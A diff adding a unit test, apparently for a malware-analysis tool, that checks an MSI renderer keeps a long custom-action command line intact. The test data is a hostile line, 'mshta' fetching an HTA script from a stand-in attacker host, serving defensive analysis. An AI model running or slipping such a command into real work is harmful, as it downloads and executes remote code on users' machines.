@@ -145,6 +145,18 @@ test('MSI: custom actions from the analyser\'s rows; an inline script becomes a 
   assert.equal(s.bodies[0].lang, 'javascript');
 });
 
+test('MSI: a command line longer than a report value is a text node whole, the Target\'s own included', () => {
+  const MSI = loadModules(['src/constants.js', 'src/inner-files.js', 'src/renderers/ole-cfb-parser.js', 'src/renderers/msi-renderer.js'], { expose: ['MsiRenderer'] });
+  const line = 'mshta http://evil.example.invalid/a.hta ' + 'A'.repeat(9000);
+  const a = new MSI.MsiRenderer()._assessCustomAction({ Action: 'Long', Type: 0x22, Source: 'TempFolder', Target: line },
+    { props: new Map(), binaries: new Map(), rows: [], helperCache: new Map() });
+  const f = { msiCustomActions: [a.fact], externalRefs: [], metadata: { customActionCount: 1 } };
+  const r = build(f, 'msi');
+  const s = r.root.children.find(c => c.kind === 'script' && c.name === 'Long');
+  assert.ok(s, 'a text node');
+  assert.equal(r.bodies[s.bodies[0].id], line);
+});
+
 test('X.509, JAR, ClickOnce, MSIX and browser extensions', () => {
   const x = groups({ x509Certs: [{ subjectStr: 'CN=a', issuerStr: 'CN=b', version: 3, serialNumber: '01',
     extensions: [{ name: 'Subject Alternative Name', value: 'DNS:a.example', critical: false }] }], summary: '1 certificate' });
